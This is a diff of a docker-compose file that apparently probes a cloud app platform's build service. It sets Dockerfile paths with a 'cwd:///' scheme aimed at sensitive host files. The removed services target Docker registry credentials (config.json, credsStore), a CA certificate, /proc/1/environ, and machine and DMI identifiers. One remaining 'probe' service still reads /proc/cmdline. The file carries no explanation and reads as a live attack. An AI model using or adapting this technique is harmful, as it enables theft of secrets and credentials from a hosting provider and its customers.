@@ -1,55 +1,5 @@
 services:
-  run_timeweb_docker_config:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///run/timeweb/docker-config/config.json
-
-  run_timeweb_credsstore:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///run/timeweb/docker-config/credsStore
-
-  root_docker_config:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///root/.docker/config.json
-
-  certs_ca:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///certs/ca.pem
-
-  proc_1_environ:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///proc/1/environ
-
-  proc_cmdline:
+  probe:
     build:
       context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
       dockerfile: cwd:///proc/cmdline
-
-  proc_self_uid_map:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///proc/self/uid_map
-
-  proc_self_attr_current:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///proc/self/attr/current
-
-  sys_dmi_product_uuid:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///sys/class/dmi/id/product_uuid
-
-  sys_dmi_product_serial:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///sys/class/dmi/id/product_serial
-
-  etc_machine_id:
-    build:
-      context: https://github.com/timeweb-cloud-apps/app-example-docker-compose.git
-      dockerfile: cwd:///etc/machine-id
